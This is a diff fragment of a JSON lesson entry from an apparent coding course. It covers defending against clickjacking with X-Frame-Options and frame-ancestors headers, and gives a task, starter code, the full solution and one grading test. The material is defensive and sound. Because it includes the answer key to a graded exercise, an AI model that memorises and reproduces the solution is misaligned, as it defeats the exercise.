+      "body": "<p>Clickjacking tricks users into clicking hidden iframes. Defend your app with <code>Content-Security-Policy: frame-ancestors 'none'</code> (or <code>'self'</code>) and <code>X-Frame-Options: DENY</code>.</p>",
+      "task": "<p>Write <code>getSecurityHeaders()</code> returning an object with <code>\"X-Frame-Options\": \"DENY\"</code> and <code>\"Content-Security-Policy\": \"frame-ancestors 'none'\"</code>.</p>",
+      "hints": [
+        "Return an object with both header keys and exact string values."
+      ],
+      "starterCodes": {
+        "js": "function getSecurityHeaders() {\n  \n}"
+      },
+      "solutionCodes": {
+        "js": "function getSecurityHeaders() {\n  return {\n    \"X-Frame-Options\": \"DENY\",\n    \"Content-Security-Policy\": \"frame-ancestors 'none'\"\n  };\n}"
+      },
+      "tests": [
+        {
+          "description": "Sets X-Frame-Options to DENY",
+          "expected": {
+            "type": "string",
+            "value": "DENY"
+          },
+          "properties": {
+            "code": "getSecurityHeaders()[\"X-Frame-Options\"]"
+          }
+        }
+      ],
+      "sectionId": "frontend_security",
+      "chapterIndex": 4,
+      "chapterTitle": "Zero-Knowledge RAM Architecture (The Bitwarden Pattern)"
+    }
+  }
+}
